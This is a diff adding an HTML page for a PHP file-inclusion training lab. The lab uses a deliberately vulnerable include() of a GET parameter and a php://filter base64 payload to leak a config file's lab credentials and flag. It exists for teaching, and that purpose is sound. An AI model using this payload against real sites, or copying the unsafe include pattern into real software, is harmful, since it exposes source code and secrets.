@@ -1,0 +1,120 @@
+<!DOCTYPE html>
+<!-- © 2026 NullTack — nulltack.com | For authorised use only. See LICENSE. -->
+<html lang="en"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="author" content="NullTack — nulltack.com">
+<title>NullTack — Lab 02 · Stream Wrappers</title>
+<link rel="stylesheet" href="assets/nulltack.css">
+</head><body>
+<div class="nt-alert">⚠ This target is <strong>intentionally vulnerable</strong>. Run it only on an isolated local machine or VM — never on a public server or one holding real data.</div>
+
+<div class="nt-app nt-app--3col">
+  <aside class="nt-side">
+    <div class="nt-brand">
+      <svg class="nt-logo" viewBox="0 0 48 48" aria-label="NullTack"><rect x="8" y="6" width="32" height="12" rx="2.5" fill="#FF8C00"/><path d="M10 24 l7 -12 h8 l-7 12 z" fill="#FF8C00"/><path d="M23 24 l7 -12 h8 l-7 12 z" fill="#FF8C00"/><polygon points="10,26 22,26 16,38" fill="#FF8C00"/><polygon points="26,26 38,26 32,38" fill="#FF8C00"/></svg>
+      <b>Null<span>Tack</span></b>
+    </div>
+    <div class="nt-tag">Hack to Learn. Learn to Defend.</div>
+    <div class="nt-navgrp">Course</div>
+    <nav class="nt-nav"><a href="#">▦ Dashboard</a></nav>
+    <div class="nt-navgrp">Labs</div>
+    <nav class="nt-nav">
+      <a href="#">01 · Intro to LFI <span class="tick done">●</span></a>
+      <a class="active" href="#">02 · Stream Wrappers <span class="tick now">◐</span></a>
+      <a href="#">03 · Remote File Inclusion <span class="tick todo">○</span></a>
+      <a href="#">04 · Log &amp; Session Poisoning <span class="tick todo">○</span></a>
+      <a href="#">05 · Traversal &amp; Filters <span class="tick todo">○</span></a>
+      <a href="#">06 · Extensions &amp; Null Bytes <span class="tick todo">○</span></a>
+      <a href="#">07 · Playground <span class="tick todo">○</span></a>
+      <a href="#">08 · Defense &amp; Mitigation <span class="tick todo">○</span></a>
+    </nav>
+    <div class="nt-progress"><div class="nt-progbar"><i></i></div><small><span>Course progress</span><span>38%</span></small></div>
+  </aside>
+
+  <main class="nt-main">
+    <div class="nt-topline">
+      <span class="nt-crumb">Labs · 02 Stream Wrappers</span>
+      <span>
+        <span class="nt-pill pill-beg">● Beginner</span>
+        <span class="nt-chip" style="margin-left:10px">⏱ ~25 min</span>
+      </span>
+    </div>
+    <h2 class="nt-h2">Lab 02 — PHP Stream Wrappers</h2>
+    <p style="color:#6B7280;margin-top:0">Read a file's source without executing it, using <code>php://filter</code>.</p>
+
+    <section class="nt-section">
+      <h3>🎯 Learning objectives</h3>
+      <ul class="nt-obj">
+        <li>Explain how PHP stream wrappers turn <code>include</code> into a read primitive.</li>
+        <li>Use <code>convert.base64-encode</code> to disclose source that would otherwise execute.</li>
+        <li>Recover credentials hidden in a config file and capture the flag.</li>
+      </ul>
+    </section>
+
+    <section class="nt-section">
+      <h3>📖 Theory</h3>
+      <p>The target includes whatever you name in <code>page</code>:</p>
+      <div class="nt-code"><span class="c">// vuln/lab02.php — intentionally vulnerable</span>
+<span class="k">include</span>(<span class="v">$_GET</span>[<span class="s">'page'</span>] . <span class="s">'.php'</span>);</div>
+      <p style="margin-bottom:0">Pointing <code>page</code> at a wrapper that base64-encodes the resource makes PHP hand you the raw source instead of running it. The appended <code>.php</code> is absorbed by the wrapper's <code>resource=</code>.</p>
+      <div class="nt-callout co-then">💡 <b>Then vs now:</b> <code>php://filter</code> needs no special PHP setting and still works on PHP 8.3. It only <i>reads</i> — code execution needs <code>data://</code> plus <code>allow_url_include=On</code> (Lab 03).</div>
+    </section>
+
+    <section class="nt-section">
+      <h3>🖥 Live target <span class="nt-vulntag">VULNERABLE</span></h3>
+      <div class="nt-console">
+        <div class="bar2"><span class="nt-dot r"></span><span class="nt-dot y"></span><span class="nt-dot g"></span>
+          <span class="nt-url">http://127.0.0.1:8088/vuln/lab02.php?page=<b>php://filter/convert.base64-encode/resource=config</b></span>
+        </div>
+        <div class="nt-out">PD9waHAKLy8gTnVsbFRhY2sgbGFiIGNvbmZpZwokREJfVVNFUiA9ICdudWxsdGFja19s
+YWInOwokREJfUEFTUyA9ICdOVHtzb3VyY2VfbGVha19pc19ub3RfZXhlY3V0aW9ufSc7
+Cj8+</div>
+      </div>
+      <p style="font-size:13px;color:#6B7280;margin-bottom:6px">Decode it (Lab 02 includes an inline decoder):</p>
+      <div class="nt-out" style="border-radius:8px">&lt;?php
+// NullTack lab config
+$DB_USER = 'nulltack_lab';
+$DB_PASS = '<span class="flag">NT{source_leak_is_not_execution}</span>';
+?&gt;</div>
+    </section>
+
+    <section class="nt-section">
+      <h3>🧪 Challenge</h3>
+      <p>Disclose <code>config.php</code>'s source and submit the password value you find.</p>
+      <div class="nt-answer">
+        <input class="nt-input" placeholder="NT{...}" value="NT{source_leak_is_not_execution}">
+        <button class="nt-btn">Submit flag</button>
+        <button class="nt-btn ghost">Reset lab</button>
+      </div>
+      <div class="nt-feedback fb-ok">✓ Correct — flag captured. Lab 02 complete (+90 pts). The secure fix is covered in Lab 08.</div>
+    </section>
+
+    <section class="nt-section">
+      <h3>💡 Hints</h3>
+      <details class="nt-hint"><summary>Hint 1 — Concept <span class="cost">−10%</span></summary><div class="body">A wrapper can transform a resource before PHP reads it. Which filter turns bytes into printable text you can copy?</div></details>
+      <details class="nt-hint"><summary>Hint 2 — Technique <span class="cost">−20%</span></summary><div class="body">The form is <code>php://filter/convert.base64-encode/resource=TARGET</code>. The code appends <code>.php</code>, so name the target without its extension.</div></details>
+      <details class="nt-hint"><summary>Hint 3 — Direction <span class="cost">−30%</span></summary><div class="body">Set <code>page=php://filter/convert.base64-encode/resource=config</code>, then base64-decode the output.</div></details>
+    </section>
+  </main>
+
+  <aside class="nt-right">
+    <h4>Progress</h4>
+    <div class="nt-status">Task 1 of 1 · <b style="color:#1F9D55">solved</b><br>Score 90 / 100 · 1 hint used</div>
+    <h4>Attack trace</h4>
+    <ul class="nt-trace" style="padding-left:0">
+      <li>page = php://filter/…/resource=config</li>
+      <li>+ ".php" → resource=config.php</li>
+      <li>wrapper: base64-encode (read)</li>
+      <li>include → source returned, not run</li>
+    </ul>
+    <h4>Related concepts</h4>
+    <div class="nt-related">
+      <a href="#">Read vs execute</a>
+      <a href="#">Conversion filters</a>
+      <a href="#">data:// &amp; RFI → Lab 03</a>
+      <a href="#">Secure file handling → Lab 08</a>
+    </div>
+  </aside>
+</div>
+<div class="nt-foot">© 2026 NullTack — nulltack.com · For authorised use only</div>
+</body></html>
